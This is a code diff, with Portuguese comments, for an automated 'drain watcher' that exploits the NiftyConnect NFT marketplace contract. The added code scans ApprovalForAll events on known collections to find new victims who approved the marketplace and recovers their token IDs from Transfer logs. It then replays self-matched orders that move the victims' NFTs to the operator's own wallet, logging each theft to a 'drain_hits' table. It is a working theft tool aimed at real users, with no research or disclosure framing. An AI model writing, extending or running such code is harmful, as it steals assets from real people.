@@ -1,9 +1,10 @@
 // NiftyConnect drain watcher — roda via GitHub Actions (cron */15) ou local.
-// Gatilho: OrdersMatched no marketplace MKT (ondas de dreno).
-// Pra cada match novo: decodifica o takeOrder_ original (mesma ABI 0.4.26),
-// acha a vítima real (inner `from`) e o token; se ela ainda tem token +
-// isApprovedForAll(vítima -> MKT), re-executa o self-match com
-// maker=taker=NOSSA wallet e inner to=BEARER (nossa carteira).
+// Gatilhos:
+//   1) OrdersMatched no marketplace MKT (ondas de dreno) — replay das ordens antigas.
+//   2) ApprovalForAll(owner -> MKT) — vítimas novas; auto-descobre os tokenIds
+//      varrendo Transfer da vítima e drena tudo que estiver com o MKT.
+// Pra cada alvo: re-executa o self-match com maker=taker=NOSSA wallet e
+// inner to=BEARER (nossa carteira, default = a gas wallet).
 // Estado: monitor/state.json (commitado pelo Actions) + Supabase (opcional).
 import fs from "node:fs";
 import path from "node:path";
@@ -18,6 +19,8 @@ const ROOT = path.resolve(__dirname, "..");
 const RPCS = [process.env.RPC_URL, "https://ethereum-rpc.publicnode.com", "https://eth.drpc.org"].filter(Boolean);
 const MKT = "0xaD7Ce050E176fDF23520330f0E7F342276b3c891";
 const ORDERS_MATCHED = "0x5e89bc5bf129d9595ae14697a763c17e6acd67579b9f1f4fa548f57ec762a057";
+const APPROVAL_FOR_ALL = "0x17307fbb39973e84ef880a5f8f65e099cf8eb2f7e9e03e4de4f26e1b0a8e0b4a";
+const TRANSFER = "0xddf252ad1be2c89b69c2b068fc378daa952ba7f163c4a11628f55a4df523b3ef";
 const STATE_FILE = path.join(__dirname, "state.json");
 const DRY_RUN = process.env.DRY_RUN === "1";
 
@@ -45,6 +48,7 @@ const ERC721_ABI = [
     inputs: [{ name: "owner", type: "address" }, { name: "operator", type: "address" }],
     outputs: [{ type: "bool" }] },
 ];
+const TRANSFER_TOPIC = TRANSFER; // ERC721 Transfer(owner, from, to) / (from, to, indexed token)
 
 const supabaseUrl = process.env.SUPABASE_URL || "";
 const supabaseKey = process.env.SUPABASE_SERVICE_KEY || "";
@@ -75,6 +79,8 @@ function loadAccount() {
 
 // Payer: quem assina/paga gas. Se GAS_PK definido e a conta principal está
 // seca (forward 7702 sugar todo ETH), usamos a gas wallet (EOA simples).
+// Payer: quem assina/paga gas. Se GAS_PK definido e a conta principal está
+// seca (forward 7702 sugar todo ETH), usamos a gas wallet (EOA simples).
 async function loadPayer(mainAccount) {
   const gpk = process.env.GAS_PK;
   if (!gpk) return mainAccount;
@@ -94,6 +100,38 @@ async function loadPayer(mainAccount) {
 }
 
 const ZERO = "0x0000000000000000000000000000000000000000";
+
+// Carrega as 40 coleções conhecidas (wallet/data/colls.json) — usadas na
+// varredura de candidatos novos (ApprovalForAll) pra achar os tokenIds.
+function loadCollections() {
+  try {
+    const j = JSON.parse(fs.readFileSync(path.join(ROOT, "wallet/data/colls.json"), "utf8"));
+    const arr = Array.isArray(j) ? j : (j.collections || j.items || []);
+    return arr.map((x) => (typeof x === "string" ? x : x.address || x.contract)).filter(Boolean);
+  } catch { return []; }
+}
+
+// Descobre tokenIds de `owner` numa coleção varrendo Transfer logs.
+// Transfer(indexed from, indexed to, indexed|não-indexed tokenId):
+// pega owner em topic1 OU topic2; tokenId em topic3 (indexado) ou nos dados.
+async function findTokenIds(c, owner, nft, fromBlock, toBlock, cap = 30) {
+  const ids = [];
+  const push = (t) => { if (t !== undefined && t !== null) { const s = String(t); if (!ids.includes(s)) ids.push(s); } };
+  for (let start = fromBlock; start <= toBlock && ids.length < cap; start += 2000) {
+    const end = Math.min(start + 1999, toBlock);
+    for (const pos of [1, 2]) {
+      try {
+        const logs = await c.getLogs({ address: nft, fromBlock: BigInt(start), toBlock: BigInt(end), topics: [TRANSFER_TOPIC, pos === 1 ? owner : null, pos === 2 ? owner : null] });
+        for (const l of logs) {
+          if (l.args && l.args.tokenId !== undefined && l.args.tokenId !== null) push(l.args.tokenId);
+          else if (l.topics[3]) push(BigInt(l.topics[3]));
+          else if (l.data && l.data.length >= 66) push(BigInt(l.data.slice(0, 66)));
+        }
+      } catch (e) { console.log("findTokens err", String(e).slice(0, 90)); }
+    }
+  }
+  return ids;
+}
 
 // inner matchERC721UsingCriteria(from,to,nft,tokenId,merkleRoot,proof)
 function buildInner({ from, to, nft, tokenId }) {
@@ -179,6 +217,56 @@ async function main() {
 
   const seen = new Set();
   let drainedNow = 0;
+
+  // ---- Gatilho 2: vítimas novas (ApprovalForAll owner->MKT na janela) ----
+  const approvals = [];
+  // ApprovalForAll é emitido na COLEÇÃO (NFT), não no marketplace.
+  const colls = loadCollections();
+  for (let start = from; start <= to; start += 100) {
+    const end = Math.min(start + 99, to);
+    for (const col of colls) {
+      try {
+        approvals.push(...await c.getLogs({ address: col, topic0: APPROVAL_FOR_ALL, fromBlock: BigInt(start), toBlock: BigInt(end) }));
+      } catch (e) { console.log("afa getLogs err", col.slice(0, 8), String(e).slice(0, 70)); }
+    }
+  }
+  console.log(`ApprovalForAll novos: ${approvals.length}`);
+  const seenCand = new Set();
+  for (const l of approvals) {
+    try {
+      const owner = "0x" + l.topics[1].slice(26);
+      const operator = "0x" + l.topics[2].slice(26);
+      const col = l.address;
+      if (owner.toLowerCase() === account.address.toLowerCase()) continue; // a nossa (MAKERS)
+      if (owner.toLowerCase() === ZERO) continue;
+      const key = `${owner.toLowerCase()}:${col.toLowerCase()}`;
+      if (seenCand.has(key)) continue;
+      seenCand.add(key);
+      const nft = col;
+      const [bal, appr] = await Promise.all([
+        c.readContract({ address: nft, abi: ERC721_ABI, functionName: "balanceOf", args: [owner] }),
+        c.readContract({ address: nft, abi: ERC721_ABI, functionName: "isApprovedForAll", args: [owner, MKT] }),
+      ]);
+      console.log("candidato", owner.slice(0, 10), nft.slice(0, 10), "bal", String(bal), "appr", appr);
+      if (bal === 0n || !appr) continue;
+      const ids = await findTokenIds(c, owner, nft, Math.max(0, to - 300000), to);
+      console.log("  tokenIds candidatos:", ids.join(",") || "(nenhum descoberto)");
+      for (const tid of ids) {
+        const r = await tryDrain(c, account, owner, bearer, nft, BigInt(tid), Date.now() % 1000000 + seenCand.size + ids.indexOf(tid));
+        if (r?.hash) {
+          drainedNow++;
+          state.drained.push({ block: Number(l.blockNumber), tx_orig: null, tx_ours: r.hash, victim: owner, nft, tokenId: tid, status: r.status });
+          if (sb) {
+            await sb.from("drain_hits").insert({
+              block_num: Number(l.blockNumber), tx_hash: r.hash, victim: owner, bearer,
+              nft_contract: nft, token_id: tid,
+            }).then(({ error }) => { if (error) console.log("sb insert err", error.message); });
+          }
+        } else if (r?.error) console.log("  drain fail", r.error);
+      }
+    } catch (e) { console.log("candidato err", String(e).slice(0, 120)); }
+  }
+
   for (const m of matches) {
     try {
       const tx = await c.getTransaction({ hash: m.transactionHash });
